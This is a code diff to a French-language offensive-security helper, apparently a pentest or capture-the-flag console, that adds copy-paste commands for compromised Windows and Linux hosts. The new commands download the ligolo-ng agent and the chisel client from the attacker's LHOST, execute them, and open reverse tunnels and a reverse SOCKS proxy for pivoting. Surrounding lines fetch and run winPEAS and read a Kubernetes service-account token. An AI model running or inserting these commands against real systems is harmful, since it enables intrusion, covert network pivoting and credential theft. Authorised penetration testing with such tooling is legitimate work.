@@ -192,12 +192,22 @@ function consoleSize() {
 function shellCommands() {
   const lh = S.state.lhost || S.lhost || "LHOST", port = S.reg.defaults.http_port || "8000";
   const base = `http://${lh}:${port}`;
+  const ligoloPort = S.reg.defaults.ligolo_port || "11601", chiselPort = S.reg.defaults.chisel_port || "8080",
+    socksPort = S.reg.defaults.socks_port || "1080";
   const { rows, cols } = consoleSize();
   if (shellOs() === "windows") return [
     ["Qui suis-je", "whoami /all & hostname & ipconfig", "Utilisateur, privilèges (SeImpersonate…), réseau"],
     ["PowerShell", "powershell -nop -ep bypass", "Passer de cmd à PowerShell"],
     ["winPEAS", `powershell -c "iwr ${base}/winPEASx64.exe -OutFile $env:TEMP\\wp.exe; & $env:TEMP\\wp.exe"`,
       `Télécharge winPEAS depuis « Servir linpeas/winpeas » (${base}) et le lance`],
+    ["ligolo agent", `powershell -c "iwr ${base}/agent.exe -OutFile $env:TEMP\\agent.exe; `
+      + `& $env:TEMP\\agent.exe -connect ${lh}:${ligoloPort} -ignore-cert"`,
+      `Télécharge l'agent ligolo-ng (agent.exe dans le dossier servi, ${base}) et se connecte directement à ligolo-proxy `
+      + `(déjà lancé dans l'onglet Pivot). Dans sa console : session, puis « ip route add <sous-réseau> dev ligolo »`],
+    ["chisel client", `powershell -c "iwr ${base}/chisel.exe -OutFile $env:TEMP\\chisel.exe; `
+      + `& $env:TEMP\\chisel.exe client ${lh}:${chiselPort} R:${socksPort}:socks"`,
+      `Télécharge le client chisel (chisel.exe dans le dossier servi, ${base}) et ouvre un tunnel SOCKS inversé vers `
+      + `ton chisel-server (déjà lancé dans l'onglet Pivot) : proxy sur 127.0.0.1:${socksPort} côté attaquant`],
     ["Ctrl-C", "\x03", "Envoie Ctrl-C au programme en cours"],
   ];
   return [
@@ -221,6 +231,14 @@ function shellCommands() {
       `Docker et Kubernetes : CDK (binaire « cdk » dans le dossier servi, ${base}) cherche les failles du conteneur`],
     ["Jeton K8s", "cat /var/run/secrets/kubernetes.io/serviceaccount/token; echo; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace",
       "Jeton du compte de service du pod : colle-le dans « API Kubernetes (kubectl) » (Énumération) pour voir ses droits"],
+    ["ligolo agent", `(curl -fso /tmp/agent ${base}/agent || wget -qO /tmp/agent ${base}/agent) && chmod +x /tmp/agent`
+      + ` && /tmp/agent -connect ${lh}:${ligoloPort} -ignore-cert || echo '[!] echec du telechargement : ${base}/agent'`,
+      `Télécharge l'agent ligolo-ng (binaire « agent » dans le dossier servi, ${base}) et se connecte directement à `
+      + `ligolo-proxy (déjà lancé dans l'onglet Pivot). Dans sa console : session, puis « ip route add <sous-réseau> dev ligolo »`],
+    ["chisel client", `(curl -fso /tmp/chisel ${base}/chisel || wget -qO /tmp/chisel ${base}/chisel) && chmod +x /tmp/chisel`
+      + ` && /tmp/chisel client ${lh}:${chiselPort} R:${socksPort}:socks || echo '[!] echec du telechargement : ${base}/chisel'`,
+      `Télécharge le client chisel (binaire « chisel » dans le dossier servi, ${base}) et ouvre un tunnel SOCKS inversé `
+      + `vers ton chisel-server (déjà lancé dans l'onglet Pivot) : proxy sur 127.0.0.1:${socksPort} côté attaquant`],
     ["Ctrl-C", "\x03", "Envoie Ctrl-C (seulement après le PTY, sinon le shell meurt)"],
   ];
 }
